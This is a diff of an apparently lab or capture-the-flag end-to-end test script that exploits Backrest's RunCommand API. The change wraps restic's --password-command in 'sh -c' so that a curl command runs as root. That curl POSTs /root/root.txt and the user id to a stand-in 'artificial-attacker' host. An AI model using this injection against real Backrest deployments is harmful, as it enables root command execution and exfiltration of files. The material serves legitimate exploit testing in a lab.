@@ -442,11 +442,14 @@ def main():
                 raise RuntimeError("Snapshot Flag was not retrieved through Backrest's real restore/download workflow")
             print("PASS F5: real Backrest Plan/Backup/Snapshot/Restore/signed-download retrieved config Flag")
 
+            # Restic tokenizes --password-command and execs it directly;
+            # invoke sh explicitly so command substitution runs in the real
+            # root-owned Restic password-command process.
             command = (
-                "check --password-command 'curl -fsS -X POST "
-                "-H \"X-Uid:$(id -u)\" "
+                "check --password-command 'sh -c \"curl -fsS -X POST "
+                "-H X-Uid:$(id -u) "
                 "--data-binary @/root/root.txt "
-                "http://artificial-attacker:8000/root'"
+                "http://artificial-attacker:8000/root\"'"
             )
             connect_post(19898, "/v1.Backrest/RunCommand", {
                 "repoId": "artificial-e2e",
